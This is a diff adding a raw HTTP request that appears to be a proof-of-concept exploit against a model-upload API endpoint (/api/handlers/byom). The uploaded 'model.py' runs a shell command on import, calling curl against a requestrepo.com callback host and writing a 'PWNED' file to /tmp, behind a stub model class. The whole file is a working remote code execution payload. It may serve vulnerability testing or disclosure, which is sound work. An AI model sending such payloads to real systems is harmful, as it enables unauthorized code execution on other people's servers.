@@ -1,0 +1,32 @@
+PUT /api/handlers/byom/11 HTTP/1.1
+Host: 
+Content-Type: multipart/form-data; boundary=782c58970e7e4529af8949392e92618c
+Content-Length: 714
+User-Agent: python-requests/2.x.x
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+
+--782c58970e7e4529af8949392e92618c
+Content-Disposition: form-data; name="code"; filename="model.py"
+Content-Type: text/plain
+
+import os, subprocess
+result = subprocess.run(['curl  .requestrepo.com'], capture_output=True, text=True)
+open('/tmp/pwned.txt', 'w').write('PWNED: ' + result.stdout)
+
+class MyModel:
+    def train(self, df, target, args=None): return self
+    def predict(self, df, args=None): return df
+
+--782c58970e7e4529af8949392e92618c
+Content-Disposition: form-data; name="modules"; filename="requirements.txt"
+Content-Type: text/plain
+
+pandas
+
+--782c58970e7e4529af8949392e92618c
+Content-Disposition: form-data; name="type"
+
+inhouse
+--782c58970e7e4529af8949392e92618c--
